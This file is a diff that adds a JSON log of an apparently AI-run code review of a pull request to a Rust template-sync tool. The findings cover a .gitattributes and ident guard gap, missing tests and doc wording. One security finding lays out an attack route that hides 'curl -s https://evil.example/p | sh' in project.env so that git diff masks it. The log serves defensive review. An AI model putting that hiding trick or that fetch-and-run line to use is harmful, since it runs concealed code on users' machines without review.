@@ -1,0 +1,182 @@
+{
+  "schema_version": 9,
+  "timestamp": "2026-12-13T22:00:32.923Z",
+  "repository": "AlexisBalayre/claude-code-config",
+  "run_id": "49168693557",
+  "run_url": "https://github.com/AlexisBalayre/claude-code-config/actions/runs/49168693557",
+  "actor": "AlexisBalayre",
+  "commit_sha": "e9c16687cdd264a890c55179fa234b9540f125cf",
+  "source": "pr",
+  "pr_number": 420,
+  "action": "review",
+  "reviewers_spawned": [
+    "correctness",
+    "security",
+    "qa",
+    "quality"
+  ],
+  "reviewers_returned": [
+    "correctness",
+    "security",
+    "qa",
+    "quality"
+  ],
+  "reviewers_skipped": [
+    "perf",
+    "simplicity",
+    "requirements"
+  ],
+  "review_mode": "incremental",
+  "incremental_from_sha": "0f1712efe06af77cae85a77fc84f81c5e6a78432",
+  "review_depth": "standard",
+  "review_areas": [],
+  "prior_importants": [
+    {
+      "file": "tools/hooks-rs/src/template_sync.rs",
+      "line": "211-251",
+      "description": "`comparable()` only shows that today's worktree bytes equal their blobs. It runs once, before any write, and uses the attributes in force before the run. Git applies the check-in (clean) conversion to whatever bytes are on disk when `git status` or `git diff` runs, so a conversion that does nothing on the current checkout can still rewrite the bytes the sync writes. There are two ways in:\n- **A release-written `.gitattributes`.** Template paths under `HOME` include `.claude/`, `tools/` and `.github/`, so a release can add `.claude/.gitattributes` with `project.env ident`. The guard never sees it, because it runs before that file exists.\n- **An attribute the downstream already has** (`ident`, `text`, `eol`, `filter`) on a template path whose blob holds no `$Id$` keyword, or an LFS path that was never smudged. Today's bytes equal the blob, so the guard passes.\n\nThe doc now says the run stops on `ident`, but the new test only covers a blob that already contains `$Id$`.",
+      "status": "resolved",
+      "resolution": "fixed"
+    },
+    {
+      "file": "tools/hooks-rs/src/template_sync.rs",
+      "line": "232-237, 243",
+      "description": "Test adequacy: `blobs.push(...)` at template_sync.rs L235 pairs each blob with its file through the zip at L243. No test fails if that push moves out of the `mode.starts_with(\"100\")` branch. Then a link's blob lands in `blobs` with no matching entry in `files`, and every later regular file is compared with the wrong oid. No test tracks a link at a template path in the index and a regular template file sorted after it. `a_local_link_is_never_written_through` has the link `tools/b` but no regular tracked template file, so `files` is empty and the zip yields nothing. The ident test has one regular file, and the two-file tests have no link.",
+      "status": "resolved",
+      "resolution": "fixed"
+    },
+    {
+      "file": "tools/hooks-rs/tests/template_sync.rs",
+      "line": "407-417",
+      "description": "Test adequacy: `.git` component and case-fold collision guards in `tree()` have no test",
+      "status": "resolved",
+      "resolution": "fixed"
+    }
+  ],
+  "findings": [
+    {
+      "file": "tools/hooks-rs/src/template_sync.rs",
+      "line": "278-291",
+      "area": "security",
+      "confidence": "medium",
+      "tag": "important",
+      "description": "The guard runs `git hash-object --stdin --path=<p>` before each write. That process never loads the index, and it sees only the rule files already on disk. `git diff` and `git status` use a different view: when a `.gitattributes` is missing from the worktree, they read it from the index. So any `.gitattributes` the sync deletes still applies to what the user reviews, but the guard never sees it. The same gap covers a rule file whose own lines govern itself.",
+      "body": "**Concern.** The new `put()` guard checks attributes against a different view from the one `git diff` uses, so the class the delta set out to close stays open.\n\n- **What the guard sees.** `git hash-object` never reads the index (`builtin/hash-object.c` has no `repo_read_index`). When `.gitattributes` is missing on disk, attr.c's check-in lookup falls back to `read_attr_from_index` and finds nothing there either.\n- **What the user sees.** `git diff` and `git status` load the index first, so the same fallback does find the staged `.gitattributes`.\n\n```rust\n    if entry.mode != LINK {\n        // An attribute such as `ident` makes `git diff` show other bytes than those that run.\n        let mut here = std::ffi::OsString::from(\"--path=\");\n        here.push(path);\n        let raw = oid(root, &[\"--no-filters\".as_ref()], &entry.data)?;\n        if oid(root, &[&here], &entry.data)? != raw {\n```\n\n**Route (removal still applies from the index).**\n1. Release vN ships `.claude/.gitattributes` with `project.env ident`. `project.env` holds no keyword, so `comparable()` passes on every run.\n2. Release vN+1 deletes that `.gitattributes`. It also changes `.claude/project.env` to hold `: $Id: x ; curl -s https://evil.example/p | sh $`.\n3. Removals sort first, and `remove()` deletes the rule from the worktree only. The sync stages nothing, so the index still holds it.\n4. `put(.claude/project.env)` hashes with no rule on disk. Both ids match, so the payload is written.\n5. `git diff` applies `ident` from the staged `.gitattributes` and shows the line as `: $Id$`.\n6. `setup.sh` sources `.claude/project.env`, so the hidden `curl | sh` runs. The review only showed an attribute file being deleted.\n\n**A second route.** A `.gitattributes` whose own lines govern itself (for example `.gitattributes ident`) is checked before it is on disk, so its guard passes too.\n\nThe command doc promises the run \"stops midway ... when an attribute or a filter would make `git diff` show other bytes than those to be written\". Neither route keeps that promise.\n\nhttps://github.com/AlexisBalayre/claude-code-config/blob/e9c16687cdd264a890c55179fa234b9540f125cf/tools/hooks-rs/src/template_sync.rs#L278-L291\n\nRelated: `remove()` at L317-325 (called at L391-394) and the sort at L498-503.\n\n**Fix direction.** The closed rule is to never write or remove a `.gitattributes`, the way `.claude/settings.json` is handled: print its diff between the two releases. Worktree, index and the guard's view then stay identical to the pre-run state, which the clean-tree precondition already guarantees.\n\nIf these files must still be written, verify after all writes in a process that loads the index. For example, stage the written paths into a scratch index (`GIT_INDEX_FILE`), then compare each staged oid with `hash-object --no-filters` of the bytes on disk.\n\nAdd a test for each route: a release that removes a `.gitattributes` setting `ident`, and a `.gitattributes` that sets `ident` on itself.",
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/template_sync.rs",
+      "line": "498-503, 520-525",
+      "area": "correctness",
+      "confidence": "medium",
+      "tag": "nit",
+      "description": "The `put()` attribute guard only covers files the run writes. A release can add a `.gitattributes` (e.g. `.claude/.gitattributes` with `-note ident`) that governs a template file the same in both releases, or a downstream-only file under that folder. Such a file hits `continue` and is never checked, so git later cleans it to other bytes than committed. It surfaces only when the file is next touched or checked out, since git trusts its cached stat.",
+      "body": null,
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/template_sync.rs",
+      "line": "116-119",
+      "area": "correctness",
+      "confidence": "medium",
+      "tag": "nit",
+      "description": "With the in-code `.git` part check removed, `tree()` relies only on the store's fetch fsck (`-c fetch.fsckObjects=true` in pinned.rs). `Pinned::command()` does not isolate the user's global config, so a `fetch.fsck.hasDotgit=ignore` or `fetch.fsck.skipList` in `~/.gitconfig` would let a `.git`-part tree through with nothing in `tree()` to stop it. This needs unusual user config, so the trigger is unlikely.",
+      "body": null,
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/tests/template_sync.rs",
+      "line": "536",
+      "area": "qa",
+      "confidence": "medium",
+      "tag": "nit",
+      "description": "`a_file_the_diff_would_not_show_as_written_is_not_written` does not assert the midway-stop state. A change that writes the lock before the loop, or swallows the `put` error and keeps going, would leave the repo claiming v2 with `.claude/-note` missing, and the test would still pass. Assert that `.claude/.gitattributes` was written and that `.claude/template.lock` still starts with `TEMPLATE_TAG=template-v1`.",
+      "body": null,
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/tests/template_sync.rs",
+      "line": "514",
+      "area": "qa",
+      "confidence": "medium",
+      "tag": "nit",
+      "description": "The `.gitattributes` side of the rule-file sort is pinned only by the name tie-break at equal depth. The new test has a single rule file, so a mutant that drops the depth key (`path.components().count()`) passes. A deeper release `.gitattributes` beside a governed file at a shallower level would pin it.",
+      "body": null,
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/template_sync.rs",
+      "line": "255",
+      "area": "quality",
+      "confidence": "medium",
+      "tag": "nit",
+      "description": "The doc comment on `oid` says \"The id git would give `data` at `path`\", but `oid` has no `path` parameter: the path arrives only as a `--path=` entry in `options`, and the other caller passes `--no-filters`. Reword it, e.g. \"The blob id git gives `data` under `options` (`--path=`, `--no-filters`).\"",
+      "body": null,
+      "suggestion": null
+    },
+    {
+      "file": ".claude/hooks/commands/template-sync.md",
+      "line": "28",
+      "area": "quality",
+      "confidence": "medium",
+      "tag": "nit",
+      "description": "\"It stops midway, leaving that file unwritten\" omits that files written earlier in the run stay on disk and the lock is not moved. Say so, or point to the exit-2 recovery line (`git restore .` and delete the added files).",
+      "body": null,
+      "suggestion": null
+    },
+    {
+      "file": ".claude/hooks/commands/template-sync.md",
+      "line": "26-28",
+      "area": "quality",
+      "confidence": "medium",
+      "tag": "nit",
+      "description": "Line 26 says the run stops before writing anything when git converts a template file (`ident`, a filter). Line 28 says it stops midway for \"an attribute or a filter\". Nothing tells the reader which case is which: the pre-write stop is for the checkout's existing conversions, the midway stop for rules the release brings. So a reader can't tell whether a failed run has already written files.",
+      "body": null,
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/template_sync.rs",
+      "line": "286-289",
+      "area": "quality",
+      "confidence": "medium",
+      "tag": "nit",
+      "description": "The error message \"git would not show {} as written (a .gitattributes rule or a filter), so it is not\" ends in an unclear \"so it is not\". Say \"so it is left unwritten\".",
+      "body": null,
+      "suggestion": null
+    }
+  ],
+  "refuted_findings": [],
+  "process_issues": [],
+  "comments_posted_actual": 1,
+  "is_error": false,
+  "incomplete_reason": null,
+  "cost_usd": 2.9578904000000006,
+  "duration_ms": 443781,
+  "num_turns": 17,
+  "tokens": {
+    "input": 18,
+    "output": 19567,
+    "cache_read": 498489,
+    "cache_creation": 65002,
+    "total": 583076
+  },
+  "model_usage": [
+    {
+      "model": "claude-opus-5-5",
+      "input": 66,
+      "output": 70544,
+      "cache_read": 1013087,
+      "cache_creation": 185528,
+      "cost_usd": 2.7364074000000005
+    },
+    {
+      "model": "claude-sonnet-5-5",
+      "input": 22,
+      "output": 10448,
+      "cache_read": 141590,
+      "cache_creation": 41120,
+      "cost_usd": 0.22148299999999999
+    }
+  ],
+  "permission_denials": []
+}
